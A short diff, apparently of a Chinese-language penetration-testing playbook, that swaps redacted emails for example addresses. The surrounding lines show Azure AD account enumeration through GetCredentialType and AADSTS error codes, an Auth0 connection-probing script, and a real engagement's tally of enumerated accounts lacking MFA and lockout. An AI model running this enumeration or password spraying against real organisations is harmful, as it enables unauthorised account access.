@@ -59,7 +59,7 @@ description: >-
 **方法**：
 ```python
 POST https://login.microsoftonline.com/common/GetCredentialType
-{"username": "<EMAIL-REDACTED>"}
+{"username": "user@example.com"}
 
 # 响应分析：
 # IfExistsResult = 0 → 用户存在
@@ -79,7 +79,7 @@ grant_type=password&username=xxx&password=wrong&client_id=<公开客户端>&reso
 # AADSTS50034 → 用户不存在
 ```
 
-**本案战果**：枚举出 19 个有效账户（11 xnes + 8 fnx），确认 `<EMAIL-REDACTED>` 无 MFA + 无 Smart Lockout（18 次失败未锁定）。
+**本案战果**：枚举出 19 个有效账户（11 xnes + 8 fnx），确认 `user@example.com` 无 MFA + 无 Smart Lockout（18 次失败未锁定）。
 
 **字典优先级**：
 ```
@@ -379,7 +379,7 @@ def auth0_recon(domain):
                    'google-oauth2', 'facebook', 'apple', 'github']
     for conn in connections:
         r = requests.post(f"https://{domain}/dbconnections/change_password",
-            json={"client_id": "test", "email": "<EMAIL-REDACTED>", "connection": conn},
+            json={"client_id": "test", "email": "user@example.com", "connection": conn},
             timeout=10)
         results[f'conn_{conn}'] = r.json().get('error', r.json().get('message', ''))[:100]
     
